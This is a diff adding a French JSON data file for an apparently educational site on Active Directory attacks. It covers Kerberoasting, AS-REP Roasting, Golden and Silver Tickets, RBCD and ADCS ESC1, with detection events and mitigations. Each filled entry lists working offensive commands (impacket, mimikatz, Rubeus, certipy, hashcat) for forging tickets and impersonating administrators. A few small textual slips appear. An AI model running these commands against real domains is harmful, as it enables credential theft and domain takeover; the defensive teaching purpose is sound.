+       "chemin": "credentials/poste/token-impersonation",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "ticket-export",
+       "nom": "Export de tickets Kerberos",
+       "niveau": "moyen",
+       "chemin": "credentials/poste/ticket-export",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "password-spraying",
+       "nom": "Password spraying",
+       "niveau": "moyen",
+       "chemin": "credentials/poste/password-spraying",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    }
+   ],
+   "attaques": []
+  },
+  {
+   "slug": "acl",
+   "nom": "ACL & GPO",
+   "sous": [
+    {
+     "slug": "droits",
+     "nom": "Droits sur les objets",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "genericall-groupe",
+       "nom": "GenericAll sur un groupe",
+       "niveau": "fort",
+       "chemin": "acl/droits/genericall-groupe",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "droits-ordinateur",
+       "nom": "Droits d'écriture sur un ordinateur",
+       "niveau": "fort",
+       "chemin": "acl/droits/droits-ordinateur",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "writeowner-writedacl",
+       "nom": "WriteOwner puis WriteDACL",
+       "niveau": "fort",
+       "chemin": "acl/droits/writeowner-writedacl",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "genericall-utilisateur",
+       "nom": "GenericAll sur un utilisateur",
+       "niveau": "moyen",
+       "chemin": "acl/droits/genericall-utilisateur",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "groupes",
+     "nom": "Groupes et délégations d'OU",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "exchange-windows-permissions",
+       "nom": "Exchange Windows Permissions",
+       "niveau": "fort",
+       "chemin": "acl/groupes/exchange-windows-permissions",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "badsuccessor",
+       "nom": "BadSuccessor",
+       "niveau": "fort",
+       "chemin": "acl/groupes/badsuccessor",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "gpo",
+     "nom": "GPO",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "gpo-abuse",
+       "nom": "GPO détournée",
+       "niveau": "fort",
+       "chemin": "acl/gpo/gpo-abuse",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    }
+   ],
+   "attaques": []
+  },
+  {
+   "slug": "confiances",
+   "nom": "Confiances",
+   "sous": [],
+   "attaques": [
+    {
+     "slug": "extrasid",
+     "nom": "ExtraSID (enfant vers parent)",
+     "niveau": "fort",
+     "chemin": "confiances/extrasid",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "trust-ticket",
+     "nom": "Trust Ticket",
+     "niveau": "fort",
+     "chemin": "confiances/trust-ticket",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    }
+   ]
+  },
+  {
+   "slug": "exchange",
+   "nom": "Exchange",
+   "sous": [],
+   "attaques": [
+    {
+     "slug": "proxylogon",
+     "nom": "ProxyLogon",
+     "niveau": "fort",
+     "chemin": "exchange/proxylogon",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "proxyshell",
+     "nom": "ProxyShell",
+     "niveau": "fort",
+     "chemin": "exchange/proxyshell",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    }
+   ]
+  },
+  {
+   "slug": "ecosysteme",
+   "nom": "Écosystème",
+   "sous": [
+    {
+     "slug": "sccm",
+     "nom": "SCCM / MECM",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "sccm-pxe",
+       "nom": "PXE — secrets dans les images",
+       "niveau": "fort",
+       "chemin": "ecosysteme/sccm/sccm-pxe",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "sccm-client-push",
+       "nom": "Client push install",
+       "niveau": "fort",
+       "chemin": "ecosysteme/sccm/sccm-client-push",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "sccm-naa",
+       "nom": "NAA et secrets de stratégie",
+       "niveau": "moyen",
+       "chemin": "ecosysteme/sccm/sccm-naa",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "sauvegardes",
+     "nom": "Sauvegardes",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "sauvegardes-ntds",
+       "nom": "Restaurer la base AD",
+       "niveau": "fort",
+       "chemin": "ecosysteme/sauvegardes/sauvegardes-ntds",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "bdd",
+     "nom": "Bases de données",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "mssql-liens",
+       "nom": "MSSQL — liens de confiance",
+       "niveau": "fort",
+       "chemin": "ecosysteme/bdd/mssql-liens",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "maj",
+     "nom": "Mises à jour",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "wsus",
+       "nom": "WSUS",
+       "niveau": "moyen",
+       "chemin": "ecosysteme/maj/wsus",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    }
+   ],
+   "attaques": []
+  },
+  {
+   "slug": "lateral",
+   "nom": "Mouvement latéral",
+   "sous": [],
+   "attaques": [
+    {
+     "slug": "pass-the-hash",
+     "nom": "Pass-the-Hash",
+     "niveau": "fort",
+     "chemin": "lateral/pass-the-hash",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "pass-the-ticket",
+     "nom": "Pass-the-Ticket",
+     "niveau": "fort",
+     "chemin": "lateral/pass-the-ticket",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "pass-the-certificate",
+     "nom": "Pass-the-Certificate",
+     "niveau": "fort",
+     "chemin": "lateral/pass-the-certificate",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "execution-distante",
+     "nom": "Exécution distante",
+     "niveau": "fort",
+     "chemin": "lateral/execution-distante",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    }
+   ]
+  },
+  {
+   "slug": "local",
+   "nom": "Escalade locale Windows",
+   "sous": [],
+   "attaques": [
+    {
+     "slug": "potato",
+     "nom": "Potato",
+     "niveau": "fort",
+     "chemin": "local/potato",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "privileges",
+     "nom": "Privilèges abusables",
+     "niveau": "fort",
+     "chemin": "local/privileges",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "groupes-integres",
+     "nom": "Groupes intégrés",
+     "niveau": "fort",
+     "chemin": "local/groupes-integres",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "printnightmare",
+     "nom": "PrintNightmare",
+     "niveau": "fort",
+     "chemin": "local/printnightmare",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "uac-bypass",
+     "nom": "Contournement d'UAC",
+     "niveau": "moyen",
+     "chemin": "local/uac-bypass",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    }
+   ]
+  },
+  {
+   "slug": "persistence",
+   "nom": "Persistance domaine",
+   "sous": [],
+   "attaques": [
+    {
+     "slug": "skeleton-key",
+     "nom": "Skeleton Key",
+     "niveau": "fort",
+     "chemin": "persistence/skeleton-key",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "dcshadow",
+     "nom": "DCShadow",
+     "niveau": "fort",
+     "chemin": "persistence/dcshadow",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "adminsdholder",
+     "nom": "AdminSDHolder",
+     "niveau": "fort",
+     "chemin": "persistence/adminsdholder",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "sid-history",
+     "nom": "SID History",
+     "niveau": "fort",
+     "chemin": "persistence/sid-history",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    },
+    {
+     "slug": "krbtgt-double-reset",
+     "nom": "krbtgt : réinitialiser deux fois",
+     "niveau": "fort",
+     "chemin": "persistence/krbtgt-double-reset",
+     "pret": false,
+     "accroche": "",
+     "diagramme": null,
+     "titreDiagramme": "",
+     "sections": []
+    }
+   ]
+  },
+  {
+   "slug": "hybride",
+   "nom": "Hybride Entra ID & ADFS",
+   "sous": [
+    {
+     "slug": "connect",
+     "nom": "Entra Connect",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "adsync",
+       "nom": "Compte de synchronisation",
+       "niveau": "fort",
+       "chemin": "hybride/connect/adsync",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "syncvalence",
+       "nom": "Syncvalence",
+       "niveau": "fort",
+       "chemin": "hybride/connect/syncvalence",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "seamless-sso",
+       "nom": "Seamless SSO",
+       "niveau": "fort",
+       "chemin": "hybride/connect/seamless-sso",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "cloud",
+     "nom": "AD vers le cloud",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "cloud-kerberos-trust",
+       "nom": "Cloud Kerberos trust",
+       "niveau": "fort",
+       "chemin": "hybride/cloud/cloud-kerberos-trust",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      },
+      {
+       "slug": "prt-theft",
+       "nom": "Vol de PRT",
+       "niveau": "fort",
+       "chemin": "hybride/cloud/prt-theft",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    },
+    {
+     "slug": "adfs",
+     "nom": "ADFS",
+     "sous": [],
+     "attaques": [
+      {
+       "slug": "adfs-golden",
+       "nom": "Golden Federation",
+       "niveau": "fort",
+       "chemin": "hybride/adfs/adfs-golden",
+       "pret": false,
+       "accroche": "",
+       "diagramme": null,
+       "titreDiagramme": "",
+       "sections": []
+      }
+     ]
+    }
+   ],
+   "attaques": []
+  }
+ ],
+ "attaques": [
+  {
+   "slug": "kerberos-cles",
+   "nom": "Kerberos : qui chiffre quoi",
+   "niveau": "fort",
+   "chemin": "kerberos/fondamentaux/kerberos-cles",
+   "pret": true,
+   "accroche": "Trois clés, trois tickets. Avant de lire les attaques, il faut voir qui chiffre quoi : le client scelle sa demande avec la clé de son compte, le KDC scelle le TGT avec la clé `krbtgt`, et le ticket de service avec la clé du service. Chaque clé volée ouvre une attaque différente.\n",
+   "diagramme": "/diagrams/kerberos-cles.html",
+   "titreDiagramme": "Kerberos — trois clés, trois tickets",
+   "sections": [
+    {
+     "titre": "Les trois clés",
+     "texte": "Une clé Kerberos, c'est le hash d'un mot de passe (ou sa version AES) utilisé comme clé de chiffrement. Le KDC possède toutes les clés du domaine ; personne d'autre ne possède la sienne.\n",
+     "points": [
+      "**Clé du compte** = hash du mot de passe de l'utilisateur. Elle sert à la pré-authentification. La voler sans pré-auth, c'est **AS-REP Roasting**.",
+      "**Clé krbtgt** = hash du compte `krbtgt`, deux fois par domaine (deux mots de passe historiques). La posséder permet de forger n'importe quel TGT : **Golden Ticket**.",
+      "**Clé du service** = hash du compte qui porte un SPN. Un ticket de service scellé avec elle se craque hors ligne : **Kerberoasting**. La posséder permet de forger ce ticket soi-même : **Silver Ticket**."
+     ]
+    },
+    {
+     "titre": "Ce qu'il faut retenir",
+     "points": [
+      "Le TGT circule toujours **scellé** : le client le transporte sans jamais pouvoir le lire.",
+      "Le **PAC** (liste de groupes, SID, droits) voyage à l'intérieur du TGT et du ticket de service — c'est lui que les forges de tickets falsifient.",
+      "Un ticket n'appelle pas le KDC à chaque usage : présenter un ticket de service forgé ne laisse **aucune trace** sur le contrôleur de domaine."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "kerberoasting",
+   "nom": "Kerberoasting",
+   "niveau": "fort",
+   "chemin": "kerberos/roasting/kerberoasting",
+   "pret": true,
+   "accroche": "Un compte du domaine, sans privilège particulier, suffit pour demander un ticket de service (TGS). Le contrôleur de domaine le chiffre avec la clé du compte de service : l'attaquant n'a plus qu'à le craquer hors ligne — vite si RC4, lentement si AES-256.\n",
+   "diagramme": "/diagrams/kerberoasting.html",
+   "titreDiagramme": "Kerberoasting — le TGS comme butin",
+   "sections": [
+    {
+     "titre": "Pourquoi ça marche",
+     "texte": "Dans un TGS, la partie chiffrée l'est avec la clé du **service** (le hash NTLM ou la clé AES du compte qui porte le SPN). Le KDC ne garde rien pour lui : il fabrique ce bloc et le renvoie à quiconque le demande, sans exiger le moindre droit sur le compte de service.\n",
+     "points": [
+      "**Prérequis** : n'importe quel compte du domaine capable de faire une requête LDAP (énumération) et une demande Kerberos.",
+      "**Butin** : un blob chiffré avec une clé dérivée d'un mot de passe — donc cassable hors ligne, sans interagir avec le DC.",
+      "**Cible idéale** : comptes de service avec un mot de passe ancien, notamment ceux dont le `msDS-SupportedEncryptionTypes` autorise encore RC4."
+     ]
+    },
+    {
+     "titre": "Comment le détecter",
+     "texte": "Côté contrôleur de domaine, tout se joue sur l'événement **4769** (demande de ticket de service) : un même compte demande des TGS pour de nombreux SPN, avec un chiffrement RC4 (etype 0x17) alors que le compte de service supporte AES, et sans ticket 4771 ou 4768 correspondant beforehand.\n",
+     "points": [
+      "**4769 en rafale** : nombre de SPN distincts demandés par un utilisateur, bien supérieur à son habitude.",
+      "**RC4 forcé** : `Options` à 0x40810010 et etype 0x17 pour un service qui a une clé AES — signature typique de Rubeus `kerberoast`.",
+      "**Parade** : mots de passe de service longs (25+ caractères) et aléatoires, comptes gMSA, désactivation de RC4."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "as-rep-roasting",
+   "nom": "AS-REP Roasting",
+   "niveau": "fort",
+   "chemin": "kerberos/roasting/as-rep-roasting",
+   "pret": true,
+   "accroche": "Le pendant du Kerberoasting, côté TGT. Pour un compte dont la pré-authentification est désactivée, le KDC répond à n'importe qui avec un AS-REP scellé par la clé du compte. Pas de mot de passe demandé, pas de vérification : le hash part dans la nature.\n",
+   "diagramme": "/diagrams/as-rep-roasting.html",
+   "titreDiagramme": "AS-REP Roasting — la pré-authentification en option",
+   "sections": [
+    {
+     "titre": "Kerberoasting contre AS-REP Roasting",
+     "points": [
+      "**Message visé** : TGS-REP (ticket de service) contre AS-REP (réponse du KDC, avant le TGT).",
+      "**Prérequis côté cible** : un compte avec SPN (souvent un compte de service) contre un compte **sans pré-authentification** (souvent un simple utilisateur).",
+      "**Prérequis côté attaquant** : un compte du domaine pour l'énumération LDAP — ou rien du tout si les noms de comptes sont déjà connus.",
+      "**Butin** : dans les deux cas le mot de passe **en clair** après crack, directement utilisable."
+     ]
+    },
+    {
+     "titre": "Pourquoi ça marche",
+     "texte": "La pré-authentification est là pour empêcher exactement cela : sans elle, le KDC accepte une demande AS-REQ anonyme et renvoie une partie chiffrée avec la clé du compte. Cette partie devient un oracle hors ligne : on essaye des mots de passe, on rechiffre, on compare.\n",
+     "points": [
+      "Le casse se repère dans l'attribut `userAccountControl` : le drapeau **DONT_REQ_PREAUTH** (`0x400000`).",
+      "C'est une case « Ne pas exiger d'authentification Kerberos préalable » dans la console — souvent cochée pour compatibilité avec de vieux systèmes."
+     ]
+    },
+    {
+     "titre": "Comment le détecter",
+     "points": [
+      "**4768** (demande de TGT) sans champ `Pre-AuthType`, c'est-à-dire sans pré-authentification, pour un compte qui n'a pas d'usage légitime de cette configuration.",
+      "Un `etype` **0x17** (RC4) sur ces demandes : la signature d'un outil qui demande explicitement du RC4.",
+      "**Parade** : trouver et corriger les comptes concernés (`Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True}`), ou les doter d'un mot de passe long et surveillé."
+     ]
+    },
+    {
+     "titre": "Outils",
+     "points": [
+      "`impacket-GetNPUsers domaine/ -usersfile comptes.txt -format hashcat -outputfile hashes.txt`",
+      "`hashcat -m 18200 hashes.txt wordlist.txt` ; côté Windows, `Rubeus asreproast /format:hashcat`."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "golden-ticket",
+   "nom": "Golden Ticket",
+   "niveau": "fort",
+   "chemin": "kerberos/forges/golden-ticket",
+   "pret": true,
+   "accroche": "Avec le hash du compte `krbtgt`, on ne vole plus de ticket : on les fabrique. Un Golden Ticket est un TGT forgé pour n'importe quel utilisateur, avec n'importe quels groupes, valable dix ans. Le KDC le déchiffre avec sa propre clé et le reconnaît comme légitime.\n",
+   "diagramme": "/diagrams/golden-ticket.html",
+   "titreDiagramme": "Golden Ticket — forger le sésame du domaine",
+   "sections": [
+    {
+     "titre": "Pourquoi ça marche",
+     "texte": "Le KDC ne garde aucune trace des tickets qu'il émet. Pour vérifier un TGT, il le déchiffre avec la clé `krbtgt` et fait confiance à ce qui est écrit dedans. Celui qui possède cette clé peut donc écrire ce qu'il veut : nom, RID, groupes, durées.\n",
+     "points": [
+      "**Prérequis** : le hash NTLM ou la clé AES du compte `krbtgt` (DSSync, dump d'un DC, sauvegarde de la base).",
+      "**Portée** : tout le domaine, tous les services, y compris ceux qui ne sont pas encore installés.",
+      "**Durée de vie** : le ticket est valable tant que le mot de passe `krbtgt` avec lequel il a été scellé n'a pas changé — resetter le mot de passe de « l'utilisateur » forgé ne sert à rien."
+     ]
+    },
+    {
+     "titre": "Comment le détecter",
+     "points": [
+      "**4769 sans 4768** : demandes de tickets de service sans demande de TGT correspondante pour le même compte.",
+      "**4769 avec un TGT anormalement ancien** : champ `Ticket Start` ou âge du ticket très supérieur à la durée de vie par défaut (10 heures).",
+      "Comptes qui n'existent pas, ou appartiennent à des groupes incohérents, vus côté services (4624, 4672).",
+      "**Parade** : réinitialiser `krbtgt` **deux fois** à chaque compromission (mot de passe actuel puis historique), et limiter l'accès à DCSync (droit `Replicating Directory Changes`)."
+     ]
+    },
+    {
+     "titre": "Outils",
+     "points": [
+      "`impacket-ticketer -domain domaine.lab -nthash <hash_krbtgt> -domain-sid S-1-5-21-… administrateur` puis `export KRB5CCNAME=administrateur.ccache`.",
+      "Côté Windows : `mimikatz \"kerberos::golden /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /krbtgt:<hash> /id:500 /ptt\"`."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "silver-ticket",
+   "nom": "Silver Ticket",
+   "niveau": "fort",
+   "chemin": "kerberos/forges/silver-ticket",
+   "pret": true,
+   "accroche": "Pas besoin du hash `krbtgt` : avec la clé d'un seul compte de service, on forge directement le ticket de service. Le contrôleur de domaine n'est jamais sollicité, et le service, lui, déchiffre avec sa propre clé : pour lui, tout est normal.\n",
+   "diagramme": "/diagrams/silver-ticket.html",
+   "titreDiagramme": "Silver Ticket — un ticket de service forgé de toutes pièces",
+   "sections": [
+    {
+     "titre": "Golden contre Silver",
+     "points": [
+      "**Clé nécessaire** : `krbtgt` (tout le domaine) contre la clé d'un **seul** compte de service.",
+      "**Ticket forgé** : le TGT, donc accès à tout contre un ticket de service, limité au service visé (CIFS sur un serveur, HTTP sur un autre).",
+      "**Passage par le KDC** : oui, il valide le TGT forgé et émet un vrai ticket de service ; non, jamais contacté.",
+      "**Traces côté DC** : 4769 sans 4768 pour le Golden ; **aucune** pour le Silver — les logs sont seulement sur le serveur du service."
+     ]
+    },
+    {
+     "titre": "Pourquoi ça marche",
+     "texte": "Le service fait confiance à ce qu'il arrive à déchiffrer avec sa propre clé. Il ne demande pas au KDC si le ticket a vraiment été émis. Les droits (le PAC) sont falsifiés en même temps que le ticket : le service voit un administrateur.\n",
+     "points": [
+      "**Prérequis** : la clé du compte de service (hash NTLM ou AES), qui sort d'un Kerberoasting réussi ou d'un DCSync.",
+      "**Limite** : un ticket CIFS ne vaut que pour le partage de fichiers ; pour WMI, pour la planification de tâches ou pour LDAP, il faut reforger un ticket pour le SPN correspondant.",
+      "Groupes restreints dans un PAC forgé : on n'obtient pas tout ce qu'un Golden Ticket donne, mais on reste invisible du DC."
+     ]
+    },
+    {
+     "titre": "Comment le détecter",
+     "points": [
+      "Sur le serveur du service : **4624** avec un compte Administrateur alors qu'il n'y a aucune ouverture de session correspondante sur le domaine.",
+      "**4769 absent** côté DC alors que le service a bien accepté un ticket : l'absence de log est elle-même un indice.",
+      "**Parade** : comptes de service sous gMSA avec mots de passe longs, désactivation de RC4, et validation du PAC par les services qui le permettent."
+     ]
+    },
+    {
+     "titre": "Outils",
+     "points": [
+      "`impacket-ticketer -domain domaine.lab -nthash <hash_service> -spn cifs/srv01.domaine.lab administrateur`.",
+      "Côté Windows : `Rubeus silver /user:Administrateur /service:cifs /target:srv01.domaine.lab /rc4:<hash> /ptt`."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "diamond-ticket",
+   "nom": "Diamond Ticket",
+   "niveau": "moyen",
+   "chemin": "kerberos/forges/diamond-ticket",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "overpass-the-hash",
+   "nom": "Overpass-the-Hash",
+   "niveau": "fort",
+   "chemin": "kerberos/conversion/overpass-the-hash",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "rbcd",
+   "nom": "RBCD",
+   "niveau": "fort",
+   "chemin": "delegations/s4u/rbcd",
+   "pret": true,
+   "accroche": "Resource-Based Constrained Delegation. Aucun mot de passe en poche, mais un droit d'écriture sur un serveur : on y inscrit l'autorisation « ce compte peut agir au nom de n'importe qui ». Le KDC s'exécute et délivre un ticket d'administrateur pour cette machine.\n",
+   "diagramme": "/diagrams/rbcd.html",
+   "titreDiagramme": "RBCD — la délégation s'écrit sur la cible",
+   "sections": [
+    {
+     "titre": "Pourquoi ça marche",
+     "texte": "Dans une délégation contrainte classique, c'est l'**administrateur du domaine** qui déclare, sur un compte de service, vers quels services il peut déléguer. Le RBCD inverse la logique : c'est l'objet **cible** qui porte la liste des comptes autorisés à agir en son nom. Et cet attribut se modifie par LDAP, comme n'importe quelle propriété.\n",
+     "points": [
+      "**Prérequis 1** : un droit d'écriture sur le compte machine ou serveur visé (`GenericWrite`, `GenericAll`, `WriteProperty`, propriété de l'objet, `WriteDACL`).",
+      "**Prérequis 2** : un compte dont on possède le mot de passe ou la clé **et qui porte un SPN**. Le plus simple : créer un compte machine, l'`MachineAccountQuota` par défaut en autorise dix.",
+      "**Butin** : un ticket de service pour n'importe quel utilisateur (administrateur du domaine compris) sur la seule machine ciblée."
+     ]
+    },
+    {
+     "titre": "Pourquoi le SPN est obligatoire",
+     "texte": "S4U est un service qui agit au nom d'un utilisateur : il faut donc être un service. Le KDC refuse S4U2Self pour un compte sans SPN. Un compte machine en a un par défaut, un utilisateur lambda non.\n"
+    },
+    {
+     "titre": "Comment le détecter",
+     "points": [
+      "**5136** : modification de l'attribut `msDS-AllowedToActOnBehalfOfOtherIdentity` d'un ordinateur — le signal le plus fiable, et rare en usage légitime.",
+      "**4769** avec l'option `0x40810000` (S4U) pour un ticket vers une machine, alors que le compte demandeur n'est pas un service connu.",
+      "**Parade** : `MachineAccountQuota` à 0, audits sur les écritures d'attributs de délégation, et revue des droits `GenericWrite` / `GenericAll` remis aux comptes du service desk."
+     ]
+    },
+    {
+     "titre": "Outils",
+     "points": [
+      "`impacket-rbcd domaine/user -delegate-from PC-MALVEILLANT$ -delegate-to SRV01$ -action write`.",
+      "`impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur domaine/PC-MALVEILLANT$ -hashes :<hash>` — puis `export KRB5CCNAME` et `impacket-psexec -k -no-pass`."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "delegation-contrainte",
+   "nom": "Délégation contrainte classique",
+   "niveau": "fort",
+   "chemin": "delegations/s4u/delegation-contrainte",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "s4u2self",
+   "nom": "S4U2Self",
+   "niveau": "fort",
+   "chemin": "delegations/s4u/s4u2self",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "delegation-non-contrainte",
+   "nom": "Délégation non contrainte",
+   "niveau": "moyen",
+   "chemin": "delegations/non-contrainte/delegation-non-contrainte",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc1",
+   "nom": "ESC1",
+   "niveau": "fort",
+   "chemin": "adcs/modeles/esc1",
+   "pret": true,
+   "accroche": "Un modèle de certificat mal configuré laisse l'inscrit écrire lui-même son identité dans la demande. On demande donc un certificat au nom de l'administrateur du domaine, la CA le signe, et ce bout de papier ouvre toutes les portes — y compris Kerberos.\n",
+   "diagramme": "/diagrams/esc1.html",
+   "titreDiagramme": "ESC1 — un certificat au nom de l'admin",
+   "sections": [
+    {
+     "titre": "Le modèle fautif",
+     "texte": "ESC1 ne dépend pas d'un bug mais de quatre cases cochées dans un même modèle de certificat, et accessibles à un compte ordinaire.\n",
+     "points": [
+      "**Le nom est fourni par l'inscrit** : drapeau `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` (`msPKI-Certificate-Name-Flag`).",
+      "**L'EKU autorise l'authentification** : Client Authentication, Any Purpose, ou pas d'EKU du tout.",
+      "**N'importe qui peut s'inscrire** : `Domain Users` ou `Authenticated Users` dans les droits d'inscription.",
+      "**Aucun garde-fou** : ni approbation par un responsable, ni nombre de signatures autorisées requis."
+     ]
+    },
+    {
+     "titre": "Pourquoi ça marche — et quand ça ne marche plus",
+     "texte": "La CA appose sa signature sur l'identité inscrite dans la demande. Elle ne compare pas le nom demandé avec l'identité de l'inscrit : c'est le rôle du modèle, et il a été configuré pour laisser faire.\n",
+     "points": [
+      "Sur un domaine **à jour**, le KDC s'appuie en priorité sur le SID embossé dans le certificat — celui de l'attaquant. ESC1 ne passe alors que si la correspondance forte n'est pas appliquée (`StrongCertificateBindingEnforcement`), ou si le compte visé autorise encore **RC4** : le KDC retombe sur l'UPN.",
+      "À défaut, le certificat reste utilisable en **Schannel** : LDAPS, RDP avec certificat, ou authentification IIS.",
+      "C'est le même schéma pour **ESC2** (EKU trop large) et **ESC3** (agent d'inscription) ; seul le levier change."
+     ]
+    },
+    {
+     "titre": "Comment le détecter",
+     "points": [
+      "Audit des modèles : `certipy find -vulnerable`, ou Locksmith côté Windows. Un seul modèle fautif suffit.",
+      "**4886 / 4887** sur la CA : demandes et émissions de certificats par un modèle donné, à comparer avec les usages attendus.",
+      "**Parade** : retirer `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`, exiger une approbation, resserrer les droits d'inscription, et appliquer `StrongCertificateBindingEnforcement`."
+     ]
+    },
+    {
+     "titre": "Outils",
+     "points": [
+      "`certipy find -dc-ip 10.0.0.10 -u user -p mdp -vulnerable`.",
+      "`certipy req -ca REDFISH-CA -template ModeleVulnerable -upn administrateur -dc-ip 10.0.0.10` puis `certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10`."
+     ]
+    }
+   ]
+  },
+  {
+   "slug": "esc2-esc3",
+   "nom": "ESC2 & ESC3",
+   "niveau": "moyen",
+   "chemin": "adcs/modeles/esc2-esc3",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc4",
+   "nom": "ESC4",
+   "niveau": "fort",
+   "chemin": "adcs/modeles/esc4",
+   "pret": false,
+   "accroche": "",
+   "diagramme": null,
+   "titreDiagramme": "",
+   "sections": []
+  },
+  {
+   "slug": "esc6",
+   "nom": "ESC6",
